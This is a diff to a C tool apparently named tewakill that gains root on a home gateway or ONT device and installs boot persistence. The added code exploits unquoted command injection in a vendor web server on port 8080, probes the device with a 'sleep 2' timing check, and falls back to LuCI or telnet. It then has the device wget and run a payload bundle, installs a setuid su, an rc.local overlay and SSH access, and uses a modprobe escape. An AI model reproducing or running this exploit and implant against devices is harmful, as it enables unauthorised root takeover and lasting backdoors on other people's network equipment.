@@ -1,6 +1,7 @@
 /* SPDX-License-Identifier: AGPL-3.0-or-later */
 /*
- * tewakill - install/uninstall boot persistence over authenticated RCE.
+ * tewakill - install/uninstall boot persistence over 8080 vendor RCE,
+ *            LuCI admin RCE, or telnet.
  *
  * install:   pull the embedded bundle, install /etc/rc.local + overlay,
  *            activate su/dropbear.
@@ -26,6 +27,7 @@
 #include <string.h>
 #include <sys/socket.h>
 #include <sys/stat.h>
+#include <sys/time.h>
 #include <sys/types.h>
 #include <sys/wait.h>
 #include <time.h>
@@ -39,6 +41,7 @@ extern const unsigned char _binary_persist_blob_tar_gz_end[];
 #define CONFIG_DEFAULT "system"
 #define SSH_PORT      22
 #define TELNET_PORT   23
+#define VENDOR_PORT   8080
 #define ONT_ROOT      "/opt/upt/apps/apps"
 #define ONT_DIR       ONT_ROOT "/opt/tewakill"
 #define ONT_SU        ONT_DIR "/su"
@@ -47,6 +50,8 @@ struct ctx {
     char host[64];
     char ip[64];
     int port;
+    int vendor_port;
+    int rce_8080;
     char cookie[256];
     char token[64];
     const char *field;
@@ -305,7 +310,7 @@ static int chunked_decode(char *body, size_t len, char **out, size_t *outlen)
 static int http_req(struct ctx *c, const char *method, const char *path,
                     const char *body, struct http *r)
 {
-    char req[2048];
+    char req[4096];
     char *raw = NULL;
     size_t rawlen = 0;
     int fd, n;
@@ -575,6 +580,150 @@ static int luci_rce(struct ctx *c, const char *cmd)
     if (c->verbose && r.body && r.bodylen)
         dbg(c, "[rce] body: %.*s", (int)r.bodylen, r.body);
     free(r.body);
+    return 0;
+}
+
+/* ---------- vendor httpd on 8080 ---------- */
+
+/*
+ * Authenticated command execution in the vendor httpd (smd :8080):
+ *
+ *   GET /createNewFolder.json?sessionKey=1&directoryname=/tmp;<cmd>;
+ *    -> cgiJson_createNewFolder -> doSystemCmd("mkdir %s") -> system()
+ *
+ * The value is not shell-quoted.  The command runs as host root.  The
+ * vendor daemon binds the session to the client IP; log in through
+ * /login.cgi with useradmin first.  After that the sessionKey parameter is
+ * ignored, so sessionKey=1 is just a compatibility placeholder.
+ */
+static double now_ms(void)
+{
+    struct timeval tv;
+
+    gettimeofday(&tv, NULL);
+    return (double)tv.tv_sec * 1000.0 + (double)tv.tv_usec / 1000.0;
+}
+
+static int vendor_rce(struct ctx *c, const char *cmd)
+{
+    char *value, *enc, *path;
+    struct http r;
+    size_t n;
+    int old, rc;
+
+    n = strlen(cmd) + 16;
+    value = malloc(n);
+    if (!value)
+        die("out of memory");
+    snprintf(value, n, "/tmp;%s;", cmd);
+    enc = urlenc(value);
+    free(value);
+
+    n = strlen(enc) + 128;
+    path = malloc(n);
+    if (!path)
+        die("out of memory");
+    snprintf(path, n, "/createNewFolder.json?sessionKey=1&directoryname=%s",
+             enc);
+    free(enc);
+
+    old = c->port;
+    c->port = c->vendor_port;
+    dbg(c, "[8080] %s", cmd);
+    rc = http_get(c, path, &r);
+    c->port = old;
+    free(path);
+    if (rc != 0)
+        return -1;
+    if (r.status != 200) {
+        fprintf(stderr, "[-] 8080 HTTP %d\n", r.status);
+        free(r.body);
+        return -1;
+    }
+    if (!r.body || !strstr(r.body, "success")) {
+        if (c->verbose && r.body && r.bodylen)
+            dbg(c, "[8080] body: %.*s", (int)r.bodylen, r.body);
+        free(r.body);
+        return -1;
+    }
+    free(r.body);
+    return 0;
+}
+
+static int rce_exec(struct ctx *c, const char *cmd)
+{
+    if (c->rce_8080)
+        return vendor_rce(c, cmd);
+    return luci_rce(c, cmd);
+}
+
+/* Establish the vendor 8080 session.  The login socket does not set a
+ * cookie; the daemon keeps the session keyed by the client IP, so a POST
+ * to login.cgi followed by main.html is enough. */
+static int vendor_login(struct ctx *c, const char *pass)
+{
+    char *pb, *body;
+    struct http r;
+    int old, rc;
+    size_t blen;
+
+    if (connect_to(c->ip, c->vendor_port, 2) < 0)
+        return -1;
+    pb = urlenc(pass);
+    blen = strlen(pb) + 64;
+    body = malloc(blen);
+    if (!body)
+        die("out of memory");
+    snprintf(body, blen, "username=useradmin&password=%s", pb);
+    free(pb);
+
+    old = c->port;
+    c->port = c->vendor_port;
+    dbg(c, "[8080] login useradmin");
+    rc = http_post(c, "/login.cgi", body, &r);
+    free(body);
+    if (rc != 0 || r.status != 200) {
+        c->port = old;
+        free(r.body);
+        return -1;
+    }
+    free(r.body);
+    r.body = NULL;
+
+    rc = http_get(c, "/main.html", &r);
+    if (rc != 0) {
+        c->port = old;
+        return -1;
+    }
+    free(r.body);
+    c->port = old;
+    return 0;
+}
+
+/*
+ * The vendor handler runs system() synchronously, so "sleep 2" turns into a
+ * timing oracle.  This avoids side effects and does not need a callback.
+ */
+static int probe_8080(struct ctx *c)
+{
+    double t0, t1;
+    int fd;
+
+    if (c->vendor_port <= 0)
+        return -1;
+    fd = connect_to(c->ip, c->vendor_port, 2);
+    if (fd < 0)
+        return -1;
+    close(fd);
+
+    t0 = now_ms();
+    if (vendor_rce(c, "sleep 2") != 0)
+        return -1;
+    t1 = now_ms();
+    dbg(c, "[8080] probe %.0f ms", t1 - t0);
+    if (t1 - t0 < 1500.0)
+        return -1;
+    printf("[+] 8080 vendor RCE (sessionKey=1)\n");
     return 0;
 }
 
@@ -1193,15 +1342,17 @@ static void usage(const char *p)
             "usage: %s install [options] [target-ip]\n"
             "       %s uninstall [options] [target-ip]\n"
             "       target defaults to 192.168.1.1\n"
-            "  -P, --password PASS    device admin password (prompt if omitted)\n"
+            "  -P, --password PASS    device admin password (8080 + LuCI)\n"
             "  -p, --port PORT        local port (default random 10000-65535)\n"
-            "      --http-port PORT   target admin port (default 80)\n"
+            "      --http-port PORT    target admin port (default 80)\n"
+            "      --vendor-port PORT  target vendor httpd port (default 8080)\n"
             "  -l, --listen IP        local bind IP (default 0.0.0.0)\n"
             "  -a, --advertise IP     IP the target connects to (default route)\n"
             "  -t, --timeout SEC      server timeout (default 120)\n"
             "  -T, --token TOKEN      skip login token scraping\n"
             "  -C, --cookie VALUE     sysauth cookie (with -T)\n"
-            "      --no-probe         skip the injection field probe\n"
+            "      --no-8080          skip the vendor 8080 RCE\n"
+            "      --no-probe         skip the LuCI injection field probe\n"
             "  -n, --dry-run          print remote commands, do nothing\n"
             "  -v, --verbose\n",
             p, p);
@@ -1213,6 +1364,7 @@ int main(int argc, char **argv)
     const char *password = NULL, *listenip = "0.0.0.0";
     const char *advert = NULL;
     int cmd, port = 0, timeout = 120, dry = 0, no_probe = 0, http_port = 80;
+    int vendor_port = VENDOR_PORT, no_8080 = 0, have_luci = 0;
     int field_set = 0;
     char pwbuf[256], advertbuf[64];
     int lfd = -1, got, i;
@@ -1255,6 +1407,8 @@ int main(int argc, char **argv)
             port = atoi(argv[++i]);
         } else if (!strcmp(a, "--http-port") && i + 1 < argc) {
             http_port = atoi(argv[++i]);
+        } else if (!strcmp(a, "--vendor-port") && i + 1 < argc) {
+            vendor_port = atoi(argv[++i]);
         } else if ((!strcmp(a, "-l") || !strcmp(a, "--listen")) && i + 1 < argc) {
             listenip = argv[++i];
         } else if ((!strcmp(a, "-a") || !strcmp(a, "--advertise")) && i + 1 < argc) {
@@ -1276,6 +1430,8 @@ int main(int argc, char **argv)
                      strncasecmp(v, "sysauth=", 8) ? "sysauth=" : "", v);
         } else if (!strcmp(a, "--no-probe")) {
             no_probe = 1;
+        } else if (!strcmp(a, "--no-8080")) {
+            no_8080 = 1;
         } else if (!strcmp(a, "-n") || !strcmp(a, "--dry-run")) {
             dry = 1;
         } else if (!strcmp(a, "-v") || !strcmp(a, "--verbose")) {
@@ -1294,8 +1450,11 @@ int main(int argc, char **argv)
         snprintf(c.host, sizeof(c.host), "192.168.1.1");
     if (port < 0 || port > 65535)
         die("bad port");
+    if (vendor_port < 0 || vendor_port > 65535)
+        die("bad vendor port");
 
     c.port = http_port;
+    c.vendor_port = vendor_port;
     {
         struct hostent *he = gethostbyname(c.host);
 
@@ -1331,56 +1490,80 @@ int main(int argc, char **argv)
     printf("[*] embedded persist bundle: %zu bytes\n", blob_len);
 
     if (dry) {
+        printf("[dry] transport order: password -> 8080 login/RCE -> LuCI -> telnet 23\n");
         if (cmd == 2) {
-            printf("[dry] try telnet 23 (telnetuser), else admin RCE\n");
-            printf("[dry] remove autostart\n");
-            printf("[dry] remove /data/su\n");
-            printf("[dry] remove /opt/tewakill\n");
+            printf("[dry] 8080: rm /data/su, overlay /etc/rc.local, "
+                   "/opt/tewakill\n");
+            printf("[dry] LuCI: remove autostart via setAppParas RCE\n");
+            printf("[dry] telnet: remove autostart via setuid su\n");
         } else {
-            printf("[dry] try telnet 23 (telnetuser), else admin RCE\n");
-            printf("[dry] telnet bundle: /var/tmp/tk (fallback /var/tk)\n");
-            printf("[dry] install persistence via RCE\n");
+            printf("[dry] 8080: /tmp/tk/install-host.sh (host root)\n");
+            printf("[dry] LuCI: /tmp/tk/install.sh + boot.sh\n");
+            printf("[dry] telnet: bundle /var/tmp/tk (fallback /var/tk)\n");
             printf("[dry] download  : http://%s:%d/p\n",
                    advert, port ? port : -1);
-            printf("[dry] install   : /tmp/tk/install.sh /tmp/tk/su\n");
-            printf("[dry] activate  : /opt/tewakill/boot.sh\n");
             printf("[dry] ssh       : ssh root@%s\n", c.ip);
         }
         return 0;
     }
 
-    if (!password) {
-        if (cmd == 2) {
-            printf("[*] trying telnet %s:%d\n", c.host, TELNET_PORT);
-            if (telnet_uninstall(&c) == 0)
-                return 0;
-        } else {
-            printf("[*] trying telnet %s:%d\n", c.host, TELNET_PORT);
-            if (telnet_install(&c, advert, blob, blob_len, port, timeout,
-                               listenip) == 0)
-                return 0;
-        }
-        fprintf(stderr, "[-] telnet path failed; falling back to admin login\n");
-        printf("device admin password: ");
+    if (!password && !c.token[0]) {
+        printf("device admin password (empty to skip 8080/LuCI): ");
         fflush(stdout);
         if (!fgets(pwbuf, sizeof(pwbuf), stdin))
-            return 1;
+            pwbuf[0] = '\0';
         pwbuf[strcspn(pwbuf, "\r\n")] = '\0';
         password = pwbuf;
     }
-    if (!*password)
-        die("empty password");
 
-    if (!c.token[0]) {
-        if (luci_login(&c, "useradmin", password) != 0)
-            return 1;
-        if (luci_token(&c) != 0) {
-            fprintf(stderr, "[-] could not scrape CSRF token; use -T TOKEN\n");
+    if (password && *password && !no_8080) {
+        if (vendor_login(&c, password) == 0 && probe_8080(&c) == 0) {
+            c.rce_8080 = 1;
+        } else {
+            fprintf(stderr, "[-] 8080 login/RCE failed; trying LuCI\n");
+        }
+    } else if (!no_8080 && (!password || !*password)) {
+        fprintf(stderr, "[-] no password; skipping 8080 login\n");
+    }
+
+    if (!c.rce_8080) {
+        if (c.token[0]) {
+            have_luci = 1;
+        } else if (password && *password) {
+            if (luci_login(&c, "useradmin", password) == 0 &&
+                luci_token(&c) == 0) {
+                have_luci = 1;
+            } else {
+                fprintf(stderr, "[-] LuCI path failed; trying telnet %s:%d\n",
+                        c.host, TELNET_PORT);
+            }
+        }
+
+        if (!have_luci) {
+            if (cmd == 2) {
+                printf("[*] trying telnet %s:%d\n", c.host, TELNET_PORT);
+                if (telnet_uninstall(&c) == 0)
+                    return 0;
+            } else {
+                printf("[*] trying telnet %s:%d\n", c.host, TELNET_PORT);
+                if (telnet_install(&c, advert, blob, blob_len, port, timeout,
+                                   listenip) == 0)
+                    return 0;
+            }
+            fprintf(stderr, "[-] telnet path failed\n");
             return 1;
         }
     }
 
     if (cmd == 2) {
+        if (c.rce_8080) {
+            if (rce_exec(&c, "rm -f /data/su; rm -f " ONT_ROOT
+                             "/etc/rc.local; rm -rf " ONT_DIR) != 0)
+                return 1;
+            printf("[+] autostart removed\n");
+            printf("    reboot to stop the running daemon\n");
+            return 0;
+        }
         if (!no_probe && port == 0) {
             int prc = field_set ? probe_target(&c, advert, 0, 10, 0)
                                 : probe_auto(&c, advert, 4);
@@ -1388,22 +1571,22 @@ int main(int argc, char **argv)
             if (prc != 0)
                 return 1;
         }
-        if (luci_rce(&c, "ln -sf /e8cvar/tmp/rootd.sock /var/tmp/rootd.sock") != 0)
+        if (rce_exec(&c, "ln -sf /e8cvar/tmp/rootd.sock /var/tmp/rootd.sock") != 0)
             return 1;
-        if (luci_rce(&c, "/opt/tewakill/su -c 'rm -f /data/su'") != 0)
+        if (rce_exec(&c, "/opt/tewakill/su -c 'rm -f /data/su'") != 0)
             return 1;
-        if (luci_rce(&c, "rm -f /var/tmp/rootd.sock") != 0)
+        if (rce_exec(&c, "rm -f /var/tmp/rootd.sock") != 0)
             return 1;
-        if (luci_rce(&c, "rm -f /etc/rc.local /opt/tewakill/rc.local") != 0)
+        if (rce_exec(&c, "rm -f /etc/rc.local /opt/tewakill/rc.local") != 0)
             return 1;
-        if (luci_rce(&c, "rm -rf /opt/tewakill") != 0)
+        if (rce_exec(&c, "rm -rf /opt/tewakill") != 0)
             return 1;
         printf("[+] autostart removed\n");
         printf("    reboot to stop the running daemon\n");
         return 0;
     }
 
-    if (!no_probe && port == 0) {
+    if (!c.rce_8080 && !no_probe && port == 0) {
         int prc = field_set ? probe_target(&c, advert, 0, 10, 0)
                             : probe_auto(&c, advert, 4);
 
@@ -1437,13 +1620,13 @@ int main(int argc, char **argv)
         char cmd[512];
 
         printf("[*] persist 1/5: prepare /tmp/tk\n");
-        if (luci_rce(&c, "rm -rf /tmp/tk;mkdir -p /tmp/tk") != 0)
+        if (rce_exec(&c, "rm -rf /tmp/tk;mkdir -p /tmp/tk") != 0)
             goto fail;
         snprintf(cmd, sizeof(cmd),
                  "/bin/busybox wget -O /tmp/t http://%s:%d/p",
                  advert, port);
         printf("[*] persist 2/5: pull http://%s:%d/p\n", advert, port);
-        if (luci_rce(&c, cmd) != 0)
+        if (rce_exec(&c, cmd) != 0)
             goto fail;
 
         got = wait_child(spid, timeout);
@@ -1456,15 +1639,24 @@ int main(int argc, char **argv)
         }
 
         printf("[*] persist 3/5: extract\n");
-        if (luci_rce(&c, "/bin/busybox tar xzf /tmp/t -C /tmp/tk") != 0)
+        if (rce_exec(&c, "/bin/busybox tar xzf /tmp/t -C /tmp/tk") != 0)
             goto fail;
-        snprintf(cmd, sizeof(cmd), "/bin/sh /tmp/tk/install.sh /tmp/tk/su");
-        printf("[*] persist 4/5: install overlay + /etc/rc.local\n");
-        if (luci_rce(&c, cmd) != 0)
+        if (c.rce_8080) {
+            snprintf(cmd, sizeof(cmd), "/bin/sh /tmp/tk/install-host.sh");
+            printf("[*] persist 4/5: host install (overlay + rc.local)\n");
+        } else {
+            snprintf(cmd, sizeof(cmd), "/bin/sh /tmp/tk/install.sh /tmp/tk/su");
+            printf("[*] persist 4/5: container install (overlay + rc.local)\n");
+        }
+        if (rce_exec(&c, cmd) != 0)
             goto fail;
-        printf("[*] persist 5/5: activate via modprobe escape\n");
-        if (luci_rce(&c, "/bin/sh /opt/tewakill/boot.sh") != 0)
-            goto fail;
+        if (!c.rce_8080) {
+            printf("[*] persist 5/5: activate via modprobe escape\n");
+            if (rce_exec(&c, "/bin/sh /opt/tewakill/boot.sh") != 0)
+                goto fail;
+        } else {
+            printf("[*] persist 5/5: su started by install-host.sh\n");
+        }
 
         printf("[+] persistence installed (overlay + /etc/rc.local)\n");
         if (wait_port(c.ip, SSH_PORT, 90) == 0) {
